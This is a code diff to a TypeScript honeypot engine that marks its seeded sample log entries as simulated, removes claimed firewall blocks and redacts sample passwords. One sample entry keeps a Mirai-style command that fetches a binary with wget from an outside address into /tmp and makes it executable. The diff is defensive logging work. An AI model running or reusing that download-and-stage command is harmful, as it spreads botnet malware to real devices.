@@ -29,6 +29,8 @@ export interface HoneypotLogEntry {
   credentials?: { username?: string; password?: string };
   command?: string;
   blocked: boolean;
+  source?: "LIVE" | "SIMULATION";
+  executionStatus?: "EXECUTED" | "NOT_ENFORCED" | "SIMULATED";
   firewallRule?: string;
   severity: "INFO" | "WARN" | "CRITICAL";
 }
@@ -323,8 +325,10 @@ export class HoneypotEngine {
         sourceIp: "185.220.101.5",
         action: "HTTP GET /.env (Environment configuration file probe)",
         payload: "GET /.env HTTP/1.1 - User-Agent: Mozilla/5.0 (compatible; CensysInspect/1.1)",
-        blocked: true,
-        firewallRule: "iptables -I INPUT -s 185.220.101.5 -j DROP",
+        blocked: false,
+        source: "SIMULATION",
+        executionStatus: "SIMULATED",
+        firewallRule: "SIMULATION ONLY — no host firewall action performed",
         severity: "CRITICAL"
       },
       {
@@ -336,10 +340,12 @@ export class HoneypotEngine {
         sourceIp: "194.26.29.112",
         sourcePort: 48922,
         action: "SSH Key Exchange & Auth probe intercepted",
-        credentials: { username: "root", password: "password123" },
+        credentials: { username: "demo-root", password: "[SIMULATED_REDACTED]" },
         payload: "SSH-2.0-libssh-0.8.1 | Auth Method: password | User: root",
-        blocked: true,
-        firewallRule: "iptables -I INPUT -s 194.26.29.112 -j DROP",
+        blocked: false,
+        source: "SIMULATION",
+        executionStatus: "SIMULATED",
+        firewallRule: "SIMULATION ONLY — no host firewall action performed",
         severity: "CRITICAL"
       },
       {
@@ -351,11 +357,13 @@ export class HoneypotEngine {
         sourceIp: "45.154.255.88",
         sourcePort: 37812,
         action: "Telnet Login & Shell Command Injection",
-        credentials: { username: "admin", password: "admin" },
+        credentials: { username: "demo-admin", password: "[SIMULATED_REDACTED]" },
         command: "cat /proc/mounts; wget http://198.51.100.8/bins/mirai.arm7 -O /tmp/drop; chmod 777 /tmp/drop",
         payload: "Mirai Botnet Staging Sequence",
-        blocked: true,
-        firewallRule: "ufw deny from 45.154.255.88",
+        blocked: false,
+        source: "SIMULATION",
+        executionStatus: "SIMULATED",
+        firewallRule: "SIMULATION ONLY — no host firewall action performed",
         severity: "CRITICAL"
       },
       {
@@ -369,6 +377,8 @@ export class HoneypotEngine {
         command: "SET_UPLINK_GAIN 12.5dB",
         payload: "VSAT Link Budget Override Attempt (Ottawa Teleport Sector)",
         blocked: false,
+        source: "SIMULATION",
+        executionStatus: "SIMULATED",
         severity: "WARN"
       }
     ];
@@ -384,7 +394,8 @@ export class HoneypotEngine {
       ...entry,
       id: `hp_log_${Date.now()}_${Math.random().toString(36).substring(2, 7)}`,
       timestamp: new Date().toLocaleTimeString(),
-      rawTimestamp: Date.now()
+      rawTimestamp: Date.now(),
+      source: entry.source ?? "LIVE"
     };
 
     this.logs.unshift(fullEntry);
